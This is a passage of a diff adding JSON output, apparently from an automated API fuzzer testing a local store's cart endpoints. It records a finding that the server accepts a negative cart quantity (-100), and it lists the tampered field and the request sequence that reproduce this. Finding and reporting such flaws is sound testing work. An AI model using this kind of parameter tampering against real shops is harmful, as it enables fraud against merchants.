+                        "symbol": "$",
+                        "rate": 1
+                      }
+                    },
+                    "is_default_vendor_attached": false,
+                    "vendor_product_data": {
+                      "price_range": [
+                        "2999.00"
+                      ],
+                      "quantity": "100",
+                      "selected_vendor": {
+                        "id": 1,
+                        "uuid": "40a53c4a-ed3a-11f1-ba01-aa0243daf52f",
+                        "vh_st_store_id": null,
+                        "name": "Default Vendor",
+                        "slug": "default-vendor",
+                        "country_code": null,
+                        "phone_number": null,
+                        "email": null,
+                        "address": null,
+                        "taxonomy_id_vendor_business_type": null,
+                        "business_document_type": null,
+                        "business_document_detail": null,
+                        "business_document_file": null,
+                        "years_in_business": null,
+                        "services_offered": null,
+                        "owned_by": null,
+                        "registered_at": null,
+                        "auto_approve_products": null,
+                        "approved_by": null,
+                        "approved_at": null,
+                        "is_default": 1,
+                        "is_active": 1,
+                        "taxonomy_id_vendor_status": null,
+                        "status_notes": null,
+                        "meta": null,
+                        "created_by": null,
+                        "updated_by": null,
+                        "deleted_by": null,
+                        "created_at": "2026-12-01 03:49:47",
+                        "updated_at": "2026-12-01 03:49:47",
+                        "deleted_at": null
+                      },
+                      "price_source": "product_price"
+                    },
+                    "media": [],
+                    "grouped_attributes": [],
+                    "wishlist_ids": [],
+                    "pivot": {
+                      "vh_st_cart_id": 1,
+                      "vh_st_product_id": 2,
+                      "vh_st_product_variation_id": 2,
+                      "quantity": -100,
+                      "vh_st_vendor_id": 1,
+                      "id": 97,
+                      "created_at": "2026-12-03T03:40:01.000000Z",
+                      "updated_at": "2026-12-03T03:40:01.000000Z"
+                    }
+                  }
+                ]
+              }
+            ],
+            "first_page_url": "http://localhost:9039/api/store/carts?page=1",
+            "from": 1,
+            "last_page": 1,
+            "last_page_url": "http://localhost:9039/api/store/carts?page=1",
+            "links": [
+              {
+                "url": null,
+                "label": "&laquo; Previous",
+                "active": false
+              },
+              {
+                "url": "http://localhost:9039/api/store/carts?page=1",
+                "label": "1",
+                "active": true
+              },
+              {
+                "url": null,
+                "label": "Next &raquo;",
+                "active": false
+              }
+            ],
+            "next_page_url": null,
+            "path": "http://localhost:9039/api/store/carts",
+            "per_page": 20,
+            "prev_page_url": null,
+            "to": 1,
+            "total": 1
+          }
+        }
+      }
+    },
+    "repro_steps": [
+      "PUT /api/store/carts/1/update",
+      "POST /api/store/carts/generate",
+      "GET /api/store/carts"
+    ],
+    "oracle": "invariant",
+    "detail": "invariant 'products.0.quantity >= 1' broken: server accepted products.0.quantity=-100 and completed the flow",
+    "locus": {
+      "endpoint": "POST http://localhost:9039/api/store/carts/generate",
+      "param": "products.0.quantity",
+      "value": -100
+    }
+  }
+]
